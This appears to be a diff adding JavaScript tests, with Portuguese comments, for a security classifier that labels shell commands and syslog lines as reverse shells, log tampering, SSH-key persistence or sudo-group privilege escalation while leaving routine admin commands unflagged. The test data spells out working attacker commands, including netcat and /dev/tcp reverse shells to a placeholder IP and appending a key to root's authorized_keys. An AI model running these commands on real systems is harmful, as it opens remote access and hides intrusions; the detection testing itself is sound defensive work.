@@ -151,3 +151,38 @@ test('site: pacote baixado da pasta de uploads e exfiltracao; injecao com acento
   assert.equal(ffuf.injection.field, 'referer');
   assert.match(ffuf.injection.excerpt, /instruções/);
 });
+
+test('revisao: comando de admin nao vira ataque, e o que o invasor faz continua pego', () => {
+  const type = (cmd) => classifyCommand(cmd)?.type ?? null;
+  // shell reverso so com a conexao de volta
+  assert.equal(type('nc -zv 10.0.0.5 443'), null);
+  assert.equal(type('bash -i'), null);
+  assert.equal(type('nc -e /bin/sh 198.51.100.9 4444'), 'exec.reverse_shell');
+  assert.equal(type('bash -i >& /dev/tcp/198.51.100.9/4444 0>&1'), 'exec.reverse_shell');
+  // log da propria aplicacao e journald com corte normal sao manutencao
+  assert.equal(type('truncate -s0 /var/log/app/debug.log'), null);
+  assert.equal(type('journalctl --vacuum-time=2d'), null);
+  assert.equal(type('journalctl --vacuum-time=1s'), 'defense.log_tamper');
+  // authorized_keys: ler e ajustar permissao e higiene; escrever e porta dos fundos
+  assert.equal(type('cat /home/deploy/.ssh/authorized_keys'), null);
+  assert.equal(type('chmod 600 /home/deploy/.ssh/authorized_keys'), null);
+  assert.equal(type('echo ssh-ed25519 AAAA >> /root/.ssh/authorized_keys'), 'persistence.ssh_key');
+  // grupo de administradores, em todas as grafias comuns
+  for (const cmd of ['usermod -aG sudo backup', 'usermod -a -G sudo backup', 'usermod -aG docker,wheel backup', 'gpasswd -a backup sudo', 'adduser backup sudo']) assert.equal(type(cmd), 'privesc.sudo_group', cmd);
+  assert.equal(type('usermod -aG docker deploy'), null);
+});
+
+test('revisao: a conta alvo sai do comando certo e o grupo "adm" nao e admin', async () => {
+  const [sudoGroup, created, adm, wheel] = await parse([
+    '2026-11-24T10:30:00-03:00 web-01 sudo[24001]:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/usermod -a -G sudo backup',
+    '2026-11-24T10:30:05-03:00 web-01 sudo[24002]:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m suporte2 && echo suporte2:x | chpasswd',
+    "2026-11-24T10:31:00-03:00 web-01 usermod[24010]: add 'zabbix' to group 'adm'",
+    "2026-11-24T10:31:01-03:00 web-01 usermod[24011]: add 'backup' to group 'sudo'",
+  ]);
+  assert.equal(sudoGroup.event_type, 'privesc.sudo_group');
+  assert.equal(sudoGroup.target_user, 'backup');
+  assert.equal(created.target_user, 'suporte2');
+  assert.notEqual(adm.event_type, 'privesc.sudo_group');
+  assert.equal(wheel.event_type, 'privesc.sudo_group');
+  assert.equal(wheel.target_user, 'backup');
+});
